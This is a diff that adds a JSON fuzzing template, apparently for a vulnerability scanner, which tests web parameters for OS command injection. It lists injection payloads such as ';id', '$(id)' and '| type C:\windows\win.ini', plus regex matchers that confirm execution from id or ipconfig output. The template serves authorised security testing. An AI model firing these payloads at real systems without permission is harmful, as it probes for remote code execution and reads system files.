@@ -1,0 +1,23 @@
+{
+  "id": "cmd-injection",
+  "type": "fuzz",
+  "attack": "params",
+  "vuln_type": "rce",
+  "info": {
+    "name": "OS Command Injection",
+    "severity": "critical",
+    "type": "rce",
+    "description": "Saida de comando (id/ipconfig) aparece na resposta - RCE confirmado.",
+    "tags": ["rce", "cmdi", "injection", "fuzz"]
+  },
+  "payloads": [
+    ";id", "|id", "||id", "&&id", "`id`", "$(id)", "%0aid", "; id #", "| id",
+    "& ipconfig", "| type C:\\windows\\win.ini"
+  ],
+  "matchers_condition": "or",
+  "matchers": [
+    {"type": "regex", "part": "body", "regex": ["uid=[0-9]+\\(.*\\) gid=[0-9]+\\("]},
+    {"type": "word", "part": "body", "words": ["Windows IP Configuration", "for 16-bit app support"], "condition": "or"}
+  ],
+  "extractors": [{"type": "regex", "part": "body", "regex": ["uid=[0-9]+\\([^)]*\\)[^\\n]*"]}]
+}
